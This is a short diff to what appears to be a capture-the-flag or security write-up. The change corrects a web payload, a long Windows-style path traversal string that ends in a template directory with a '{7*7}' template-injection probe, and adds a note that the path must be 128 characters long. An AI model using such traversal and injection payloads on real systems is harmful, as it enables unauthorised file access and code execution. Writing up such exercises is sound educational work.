@@ -114,10 +114,13 @@ first we need to overcome the rgx, so instead of '\' we can use '/' and instead 
 ..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\app\templates\errors\testt{7*7}
 ```
 
+* NOTE: make sure that the length of the path is 128!
 
 
-
-
+so the right payload is: 
+```
+..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\app\templates\errors\testtt{7*7}
+```
 
 
 
